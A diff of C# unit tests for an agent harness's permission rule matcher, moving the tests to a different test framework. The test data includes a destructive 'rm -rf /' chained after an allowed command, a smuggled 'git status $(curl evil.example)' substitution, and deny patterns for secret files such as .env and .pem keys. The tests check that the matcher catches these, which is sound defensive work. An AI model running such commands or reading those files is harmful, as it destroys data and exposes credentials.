@@ -2,26 +2,26 @@ using BlazeHarness.Core.Permissions;
 
 namespace BlazeHarness.Core.Tests.Unit.Permissions;
 
-public sealed class RuleMatcherTests
+internal sealed class RuleMatcherTests
 {
-    [Theory]
-    [InlineData("git push*", "git push origin main", true)]
-    [InlineData("git push*", "git pull", false)]
-    [InlineData("git push*", "echo hi && git push", true)]
-    [InlineData("npm run ?", "npm run b", true)]
-    [InlineData("npm run ?", "npm run build", false)]
-    [InlineData("rm -rf *", "ls; rm -rf build", true)]
-    public void ForCommand_DenyRule_MatchesWholeCommandOrAnyPart(string pattern, string command, bool expected)
+    [Test]
+    [Arguments("git push*", "git push origin main", true)]
+    [Arguments("git push*", "git pull", false)]
+    [Arguments("git push*", "echo hi && git push", true)]
+    [Arguments("npm run ?", "npm run b", true)]
+    [Arguments("npm run ?", "npm run build", false)]
+    [Arguments("rm -rf *", "ls; rm -rf build", true)]
+    public async Task ForCommand_DenyRule_MatchesWholeCommandOrAnyPart(string pattern, string command, bool expected)
     {
         // Act
         var rule = RuleMatcher.ForCommand([Shell(PermissionVerdict.Deny, pattern)], command);
 
         // Assert
-        (rule is not null).Should().Be(expected);
+        await Assert.That(rule is not null).IsEqualTo(expected);
     }
 
-    [Fact]
-    public void ForCommand_RuleWithManyWildcardsOnALongCommand_StillDecides()
+    [Test]
+    public async Task ForCommand_RuleWithManyWildcardsOnALongCommand_StillDecides()
     {
         // Arrange
         var command = "echo " + new string('a', 20_000) + "c";
@@ -32,23 +32,23 @@ public sealed class RuleMatcherTests
         var hit = RuleMatcher.ForCommand(rules, command + "b");
 
         // Assert
-        miss.Should().BeNull();
-        hit.Should().NotBeNull();
+        await Assert.That(miss).IsNull();
+        await Assert.That(hit).IsNotNull();
     }
 
-    [Fact]
-    public void ForCommand_AllowRule_NeedsEveryPartToMatch()
+    [Test]
+    public async Task ForCommand_AllowRule_NeedsEveryPartToMatch()
     {
         // Arrange
         PermissionRule[] rules = [Shell(PermissionVerdict.Allow, "git status*")];
 
         // Assert
-        RuleMatcher.ForCommand(rules, "git status -s").Should().NotBeNull();
-        RuleMatcher.ForCommand(rules, "git status && rm -rf /").Should().BeNull();
+        await Assert.That(RuleMatcher.ForCommand(rules, "git status -s")).IsNotNull();
+        await Assert.That(RuleMatcher.ForCommand(rules, "git status && rm -rf /")).IsNull();
     }
 
-    [Fact]
-    public void ForCommand_AllowRule_IgnoresACommandItCannotRead()
+    [Test]
+    public async Task ForCommand_AllowRule_IgnoresACommandItCannotRead()
     {
         // Arrange
         PermissionRule[] rules = [Shell(PermissionVerdict.Allow, "git status*")];
@@ -57,11 +57,11 @@ public sealed class RuleMatcherTests
         var rule = RuleMatcher.ForCommand(rules, "git status $(curl evil.example)");
 
         // Assert
-        rule.Should().BeNull();
+        await Assert.That(rule).IsNull();
     }
 
-    [Fact]
-    public void ForCommand_LaterRule_Wins()
+    [Test]
+    public async Task ForCommand_LaterRule_Wins()
     {
         // Arrange
         var allow = Shell(PermissionVerdict.Allow, "git *");
@@ -71,11 +71,11 @@ public sealed class RuleMatcherTests
         var rule = RuleMatcher.ForCommand([allow, ask], "git push");
 
         // Assert
-        rule.Should().Be(ask);
+        await Assert.That(rule).IsEqualTo(ask);
     }
 
-    [Fact]
-    public void ForCommand_RefuseRule_BeatsALaterAllow()
+    [Test]
+    public async Task ForCommand_RefuseRule_BeatsALaterAllow()
     {
         // Arrange
         var deny = Shell(PermissionVerdict.Deny, "git push*");
@@ -85,53 +85,53 @@ public sealed class RuleMatcherTests
         var rule = RuleMatcher.ForCommand([deny, allow], "git push");
 
         // Assert
-        rule.Should().Be(deny);
+        await Assert.That(rule).IsEqualTo(deny);
     }
 
-    [Fact]
-    public void ForCommand_FileRule_IsNotUsed()
+    [Test]
+    public async Task ForCommand_FileRule_IsNotUsed()
     {
         // Act
         var rule = RuleMatcher.ForCommand([File(PermissionVerdict.Deny, "*")], "ls");
 
         // Assert
-        rule.Should().BeNull();
+        await Assert.That(rule).IsNull();
     }
 
-    [Theory]
-    [InlineData("**/.env", "/work/.env", true)]
-    [InlineData("**/.env", "/work/app/config/.env", true)]
-    [InlineData("**/.env", "/work/.env.example", false)]
-    [InlineData("*.pem", "/work/key.pem", true)]
-    [InlineData("*.pem", "/work/keys/key.pem", false)]
-    [InlineData("secrets/**", "/work/secrets/a/b.txt", true)]
-    [InlineData("secrets/**", "/work/other/secrets/a.txt", false)]
-    [InlineData("/etc/**", "/etc/hosts", true)]
-    [InlineData("a?.txt", "/work/ab.txt", true)]
-    [InlineData("a?.txt", "/work/abc.txt", false)]
-    public void ForPaths_Pattern_MatchesRelativeOrFullPath(string pattern, string path, bool expected)
+    [Test]
+    [Arguments("**/.env", "/work/.env", true)]
+    [Arguments("**/.env", "/work/app/config/.env", true)]
+    [Arguments("**/.env", "/work/.env.example", false)]
+    [Arguments("*.pem", "/work/key.pem", true)]
+    [Arguments("*.pem", "/work/keys/key.pem", false)]
+    [Arguments("secrets/**", "/work/secrets/a/b.txt", true)]
+    [Arguments("secrets/**", "/work/other/secrets/a.txt", false)]
+    [Arguments("/etc/**", "/etc/hosts", true)]
+    [Arguments("a?.txt", "/work/ab.txt", true)]
+    [Arguments("a?.txt", "/work/abc.txt", false)]
+    public async Task ForPaths_Pattern_MatchesRelativeOrFullPath(string pattern, string path, bool expected)
     {
         // Act
         var rule = RuleMatcher.ForPaths([File(PermissionVerdict.Deny, pattern)], [path], "/work");
 
         // Assert
-        (rule is not null).Should().Be(expected);
+        await Assert.That(rule is not null).IsEqualTo(expected);
     }
 
-    [Fact]
-    public void ForPaths_AllowRule_NeedsEveryPathCovered()
+    [Test]
+    public async Task ForPaths_AllowRule_NeedsEveryPathCovered()
     {
         // Arrange
         PermissionRule[] rules = [File(PermissionVerdict.Allow, "docs/**")];
 
         // Assert
-        RuleMatcher.ForPaths(rules, ["/work/docs/a.md"], "/work").Should().NotBeNull();
-        RuleMatcher.ForPaths(rules, ["/work/docs/a.md", "/work/src/b.cs"], "/work").Should().BeNull();
-        RuleMatcher.ForPaths(rules, [], "/work").Should().BeNull();
+        await Assert.That(RuleMatcher.ForPaths(rules, ["/work/docs/a.md"], "/work")).IsNotNull();
+        await Assert.That(RuleMatcher.ForPaths(rules, ["/work/docs/a.md", "/work/src/b.cs"], "/work")).IsNull();
+        await Assert.That(RuleMatcher.ForPaths(rules, [], "/work")).IsNull();
     }
 
-    [Fact]
-    public void ForPaths_OnePathRefused_RefusesTheCall()
+    [Test]
+    public async Task ForPaths_OnePathRefused_RefusesTheCall()
     {
         // Arrange
         PermissionRule[] rules = [File(PermissionVerdict.Allow, "**"), File(PermissionVerdict.Deny, "**/.env")];
@@ -140,30 +140,30 @@ public sealed class RuleMatcherTests
         var rule = RuleMatcher.ForPaths(rules, ["/work/a.txt", "/work/.env"], "/work");
 
         // Assert
-        rule.Should().NotBeNull();
-        rule.Action.Should().Be(PermissionVerdict.Deny);
+        await Assert.That(rule).IsNotNull();
+        await Assert.That(rule.Action).IsEqualTo(PermissionVerdict.Deny);
     }
 
-    [Theory]
-    [InlineData("files/read", true)]
-    [InlineData("files/*", true)]
-    [InlineData("*/read", true)]
-    [InlineData("*", true)]
-    [InlineData("files/rea?", true)]
-    [InlineData("files/write", false)]
-    [InlineData("other/*", false)]
-    [InlineData("file/*", false)]
-    public void ForMcpTool_Pattern_MatchesServerSlashTool(string pattern, bool expected)
+    [Test]
+    [Arguments("files/read", true)]
+    [Arguments("files/*", true)]
+    [Arguments("*/read", true)]
+    [Arguments("*", true)]
+    [Arguments("files/rea?", true)]
+    [Arguments("files/write", false)]
+    [Arguments("other/*", false)]
+    [Arguments("file/*", false)]
+    public async Task ForMcpTool_Pattern_MatchesServerSlashTool(string pattern, bool expected)
     {
         // Act
         var rule = RuleMatcher.ForMcpTool([Mcp(PermissionVerdict.Ask, pattern)], "files", "read");
 
         // Assert
-        (rule is not null).Should().Be(expected);
+        await Assert.That(rule is not null).IsEqualTo(expected);
     }
 
-    [Fact]
-    public void ForMcpTool_DenyAndAllowBothMatch_Denies()
+    [Test]
+    public async Task ForMcpTool_DenyAndAllowBothMatch_Denies()
     {
         // Arrange
         PermissionRule[] rules = [Mcp(PermissionVerdict.Deny, "files/*"), Mcp(PermissionVerdict.Allow, "*")];
@@ -172,18 +172,18 @@ public sealed class RuleMatcherTests
         var rule = RuleMatcher.ForMcpTool(rules, "files", "read");
 
         // Assert
-        rule.Should().NotBeNull();
-        rule.Action.Should().Be(PermissionVerdict.Deny);
+        await Assert.That(rule).IsNotNull();
+        await Assert.That(rule.Action).IsEqualTo(PermissionVerdict.Deny);
     }
 
-    [Fact]
-    public void ForMcpTool_RulesForOtherTargets_AreIgnored()
+    [Test]
+    public async Task ForMcpTool_RulesForOtherTargets_AreIgnored()
     {
         // Act
         var rule = RuleMatcher.ForMcpTool([Shell(PermissionVerdict.Deny, "*"), File(PermissionVerdict.Deny, "**")], "files", "read");
 
         // Assert
-        rule.Should().BeNull();
+        await Assert.That(rule).IsNull();
     }
 
     private static PermissionRule Mcp(PermissionVerdict action, string pattern)
